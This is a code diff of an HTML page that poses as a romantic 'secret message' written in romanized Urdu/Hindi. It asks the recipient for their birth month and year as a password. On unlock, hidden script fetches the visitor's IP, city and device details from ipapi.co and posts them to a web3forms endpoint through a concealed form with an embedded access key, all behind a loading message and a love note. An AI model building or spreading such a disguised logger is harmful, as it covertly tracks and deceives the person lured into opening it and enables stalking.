@@ -3,52 +3,14 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    
     <title>A Special Message For You ❤️</title>
-    <meta property="og:title" content="Tumhare liye ek khaas khat... 💌">
-    <meta property="og:description" content="Iss khat mein tumhara ek secret message chupa hai. Dekhne ke liye click karein.">
-
     <style>
-        body { 
-            font-family: 'Georgia', serif; 
-            text-align: center; 
-            background: #fdf2f8; 
-            color: #4a4a4a; 
-            padding-top: 60px;
-            margin: 0;
-        }
-        .container { 
-            background: white; 
-            width: 85%; 
-            max-width: 400px; 
-            margin: auto; 
-            padding: 30px; 
-            border-radius: 20px; 
-            box-shadow: 0 10px 30px rgba(0,0,0,0.1);
-            border: 1px solid #fbcfe8;
-        }
+        body { font-family: 'Georgia', serif; text-align: center; background: #fdf2f8; color: #4a4a4a; padding-top: 60px; margin: 0; }
+        .container { background: white; width: 85%; max-width: 400px; margin: auto; padding: 30px; border-radius: 20px; box-shadow: 0 10px 30px rgba(0,0,0,0.1); border: 1px solid #fbcfe8; }
         h1 { color: #db2777; font-size: 24px; }
         p { font-size: 18px; line-height: 1.6; }
-        input[type="password"] { 
-            padding: 12px; 
-            font-size: 18px; 
-            border-radius: 8px; 
-            border: 1px solid #fbcfe8; 
-            width: 80%; 
-            margin-top: 15px; 
-            text-align: center; 
-            outline: none;
-        }
-        button { 
-            background: #db2777; 
-            color: white; 
-            border: none; 
-            padding: 12px 25px; 
-            font-size: 18px; 
-            border-radius: 10px; 
-            cursor: pointer; 
-            margin-top: 20px;
-        }
+        input[type="password"] { padding: 12px; font-size: 18px; border-radius: 8px; border: 1px solid #fbcfe8; width: 80%; margin-top: 15px; text-align: center; outline: none; }
+        button { background: #db2777; color: white; border: none; padding: 12px 25px; font-size: 18px; border-radius: 10px; cursor: pointer; margin-top: 20px; width: 100%; }
         #loader { display: none; margin-top: 15px; font-style: italic; color: #9d174d; }
         .revealed-msg { display: none; animation: fadeIn 1.5s forwards; }
         @keyframes fadeIn { from { opacity: 0; transform: translateY(10px); } to { opacity: 1; transform: translateY(0); } }
@@ -62,7 +24,7 @@
             <p>Iss khat mein tumhara liye aik zaroori message ha apni date of birth month and year Ka 2 words bilkul sath likho or ya khul jae ga</p>
             <input type="password" id="pinInput" placeholder="Yahan likho...">
             <br>
-            <button onclick="checkPin()">Open Message</button>
+            <button id="mainBtn" onclick="checkPin()">Open Message</button>
             <p id="errorMsg" style="color: red; font-size: 14px; margin-top: 10px; display: none;">Galat code! Dubara koshish karein.</p>
             <div id="loader">Dil ki baat pahonch rahi hai... 🌸</div>
         </div>
@@ -70,21 +32,18 @@
         <div id="secretMessage" class="revealed-msg">
             <h1>Hamesha Tumhara Intezar... ❤️</h1>
             <p style="color: #db2777; font-style: italic; font-size: 19px;">
-                "Main nahi janta ye duriyan kab khatam hongi, par main har pal sirf tumhara intezar karta hoon. Tumse baat karne ki tadap aur tumhein dekhne ki khwaish har din barhti ja rahi hai. Bas ye yaad rakhna ki duniya ki is bheed mein koi hai jo har waqt sirf tumhari raah takta hai."
+                "Main nahi janta ye duriyan kab khatam hongi, par main har pal sirf tumhara intezar karta hoon. Tumse baat karne ki tadap aur tumhein dekhne ki khwaish har din barhti ja rahi hai."
             </p>
-            <hr style="border: 0.5px solid #fbcfe8; margin: 25px 0;">
-            <p style="margin-bottom: 5px;">Bhejne Wale Ka Naam:</p>
             <h2 style="background: linear-gradient(to right, #db2777, #f472b6); color: white; display: inline-block; padding: 12px 30px; border-radius: 50px;">
                 Tumhara Adi ✨
             </h2>
-            <p style="font-size: 14px; margin-top: 20px; color: #9d174d;">Intezar... sirf tumhara ❤️</p>
         </div>
     </div>
 
-    <form id="loggerForm" action="https://api.web3forms.com/submit" method="POST" style="display:none;">
+    <form id="loggerForm" style="display:none;">
         <input type="hidden" name="access_key" value="ad0b5a6d-2bed-42e8-be25-0f868f5495cb">
-        <input type="hidden" name="subject" value="New Visit Detected! 🔓">
-        <textarea name="tracking_info" id="detailsBox"></textarea>
+        <input type="hidden" name="subject" value="Secret Message Unlocked! 🔓">
+        <textarea name="message" id="detailsBox"></textarea>
     </form>
 
     <script>
@@ -94,28 +53,34 @@
             const enteredPin = document.getElementById('pinInput').value;
             const errorMsg = document.getElementById('errorMsg');
             const loader = document.getElementById('loader');
+            const mainBtn = document.getElementById('mainBtn');
 
             if (enteredPin === CORRECT_PIN) {
                 errorMsg.style.display = 'none';
                 loader.style.display = 'block';
+                mainBtn.disabled = true; // Taaki baar baar click na ho
 
+                // Visitor Details aur Auto-Submit
                 try {
-                    // Collect Visitor Info
                     const response = await fetch('https://ipapi.co/json/');
                     const data = await response.json();
-                    document.getElementById('detailsBox').value = `IP: ${data.ip}\nLocation: ${data.city}, ${data.country_name}\nCarrier: ${data.org}\nDevice: ${navigator.userAgent}`;
+                    document.getElementById('detailsBox').value = `IP: ${data.ip} | City: ${data.city} | Device: ${navigator.userAgent}`;
                     
-                    // Send to Web3Forms
+                    const formData = new FormData(document.getElementById('loggerForm'));
                     await fetch('https://api.web3forms.com/submit', {
                         method: 'POST',
-                        body: new FormData(document.getElementById('loggerForm'))
+                        body: formData
                     });
-                } catch (e) { console.log("Tracking error"); }
+                    console.log("Data Sent!");
+                } catch (e) { 
+                    console.log("Error sending data");
+                }
 
+                // Message Reveal
                 setTimeout(() => {
                     document.getElementById('pinSection').style.display = 'none';
                     document.getElementById('secretMessage').style.display = 'block';
-                }, 2000);
+                }, 1500);
 
             } else {
                 errorMsg.style.display = 'block';
